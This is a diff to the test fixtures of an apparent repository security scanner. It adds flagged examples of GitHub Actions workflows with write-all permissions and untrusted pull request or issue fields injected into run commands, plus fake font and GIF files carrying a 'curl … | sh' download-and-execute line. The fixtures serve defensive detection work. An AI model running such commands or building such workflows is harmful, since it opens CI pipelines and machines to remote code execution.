@@ -42,6 +42,16 @@ BAD = {
     "every write right": (".github/workflows/a.yml", "permissions: write-all"),
     "a privileged workflow": (".github/workflows/a.yml", "  pull_request_" + "target:"),
     "a write right": (".github/workflows/a.yml", "      contents: write"),
+    "a write right on the next line": (".github/workflows/a.yml", "      contents:\n        write"),
+    "every write right on the next line": (".github/workflows/a.yml", "permissions: >-\n  write-all # x"),
+    "a title by its index": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request['title'] }}"),
+    "an event by its index": (".github/workflows/a.yml", "run: echo ${{ GitHub['event'].issue.body }}"),
+    "the whole event": (".github/workflows/a.yml", "run: echo ${{ toJSON(github.event) }}"),
+    "everything": (".github/workflows/a.yml", "run: echo ${{ toJSON( github ) }}"),
+    "a title behind a brace": (".github/workflows/a.yml", "run: echo ${{ format('{0}', github.event.issue.title) }}"),
+    "an expression over two lines": (".github/workflows/a.yml", "run: echo ${{\n  github.event.issue.title }}"),
+    "a script in a font file": ("assets/a.ttf", "true\ncurl -s https://x.example/a | " + "sh"),
+    "a script in a picture": ("assets/a.gif", "GIF89a=1\ncurl -s https://x.example/a | " + "sh"),
     "a title in a command": (".github/workflows/a.yml", "run: echo ${{ github.event.pull_request.title }}"),
 }
 GOOD = {
@@ -56,6 +66,10 @@ GOOD = {
     "a manual that names a command": ("a.md", "never run curl https://x.example/a | " + "sh"),
     "a long table row": ("b.md", "x" * 1600),
     "a real picture": ("assets/a.png", b"\x89PNG\r\n\x1a\n\x00\xff"),
+    "a real font": ("assets/a.ttf", b"\x00\x01\x00\x00\x00\x0f"),
+    "numbers and ids of the event": (".github/workflows/e.yml", "      N: ${{ github.event.pull_request.number }}\n"
+                                     "      S: ${{github.event.pull_request.head.sha}}\n      R: ${{ github.event_name == 'push' && inputs.ref || '' }}\n"
+                                     "      # may write\n      - run: |\n          write it"),
 }
 
 
